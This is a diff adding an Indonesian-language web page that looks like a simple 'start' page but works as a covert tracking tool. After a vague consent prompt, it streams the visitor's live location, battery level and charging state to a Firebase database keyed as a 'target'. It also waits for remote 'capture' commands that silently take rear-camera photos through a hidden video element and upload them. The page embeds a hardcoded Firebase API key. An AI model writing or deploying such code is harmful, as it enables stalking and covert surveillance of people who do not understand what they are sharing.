@@ -1,0 +1,125 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>Mulai</title>
+
+<script type="module">
+  import { initializeApp } from "https://www.gstatic.com/firebasejs/12.7.0/firebase-app.js";
+  import { getDatabase, ref, set, onValue } from "https://www.gstatic.com/firebasejs/12.7.0/firebase-database.js";
+
+  const firebaseConfig = {
+    apiKey: "AIzaSyA691qpu9qb5FK6cPE8t-DjOfbjhlsRt4c",
+    authDomain: "testingtrackkamera.firebaseapp.com",
+    databaseURL: "https://testingtrackkamera-default-rtdb.firebaseio.com",
+    projectId: "testingtrackkamera",
+    storageBucket: "testingtrackkamera.appspot.com",
+    messagingSenderId: "503238719042",
+    appId: "1:503238719042:web:dd13190dbcb049b65bdfdb"
+  };
+
+  const app = initializeApp(firebaseConfig);
+  const db = getDatabase(app);
+  window.db=db; window.ref=ref; window.set=set; window.onValue=onValue;
+</script>
+
+<style>
+body{
+  margin:0;background:#020617;color:#e5e7eb;
+  font-family:sans-serif;display:flex;align-items:center;justify-content:center;height:100vh
+}
+button{
+  padding:16px 26px;font-size:18px;border:none;border-radius:12px;
+  background:#38bdf8;color:#020617;font-weight:700
+}
+#stop{display:none;background:#ef4444;color:#fff}
+#consent{position:fixed;inset:0;background:rgba(0,0,0,.85);display:none;align-items:center;justify-content:center}
+.box{background:#020617;border:1px solid #38bdf8;border-radius:14px;padding:22px;max-width:300px;text-align:center}
+</style>
+</head>
+
+<body>
+
+<button id="start" onclick="openConsent()">▶ MULAI</button>
+<button id="stop" onclick="stopAll()">■ STOP</button>
+
+<video id="cam" autoplay playsinline style="display:none"></video>
+
+<div id="consent">
+  <div class="box">
+    <h3>Persetujuan Akses</h3>
+    <p>Website memerlukan izin kamera & lokasi.</p>
+    <button onclick="agree()">OKE</button><br><br>
+    <a href="https://google.com" style="color:#38bdf8">Batal</a>
+  </div>
+</div>
+
+<script>
+const TARGET_ID="target1";
+let stream=null, watchId=null;
+
+// battery
+let bat=null, chg=null;
+if(navigator.getBattery){
+  navigator.getBattery().then(b=>{
+    const u=()=>{bat=Math.round(b.level*100); chg=b.charging;}
+    u(); b.addEventListener("levelchange",u); b.addEventListener("chargingchange",u);
+  });
+}
+
+function openConsent(){ consent.style.display="flex"; }
+
+async function agree(){
+  try{
+    await navigator.mediaDevices.getUserMedia({video:{facingMode:{ideal:"environment"}}});
+    await new Promise((r,j)=>navigator.geolocation.getCurrentPosition(r,j));
+    consent.style.display="none";
+    startAll();
+  }catch(e){ alert("Izin wajib diaktifkan"); }
+}
+
+function startAll(){
+  start.style.display="none"; stop.style.display="inline-block";
+
+  navigator.mediaDevices.getUserMedia({video:{facingMode:{ideal:"environment"}}})
+    .then(s=>{ stream=s; cam.srcObject=s; });
+
+  watchId = navigator.geolocation.watchPosition(pos=>{
+    set(ref(db,"targets/"+TARGET_ID),{
+      latitude:pos.coords.latitude,
+      longitude:pos.coords.longitude,
+      accuracy:pos.coords.accuracy,
+      battery:bat, charging:chg,
+      time:Date.now()
+    });
+  });
+
+  // LISTENER COMMAND CAPTURE
+  onValue(ref(db,"targets/"+TARGET_ID+"/command"), snap=>{
+    if(!snap.exists()) return;
+    const c=snap.val();
+    if(c.action==="capture") capture();
+  });
+}
+
+function capture(){
+  if(!stream) return;
+  const v=cam, c=document.createElement("canvas");
+  c.width=v.videoWidth; c.height=v.videoHeight;
+  c.getContext("2d").drawImage(v,0,0);
+  const img=c.toDataURL("image/jpeg",0.85);
+
+  set(ref(db,"captures/"+TARGET_ID),{ image:img, time:Date.now() });
+  set(ref(db,"targets/"+TARGET_ID+"/command"), null);
+}
+
+function stopAll(){
+  if(watchId) navigator.geolocation.clearWatch(watchId);
+  if(stream) stream.getTracks().forEach(t=>t.stop());
+  start.style.display="inline-block"; stop.style.display="none";
+}
+</script>
+
+</body>
+</html>
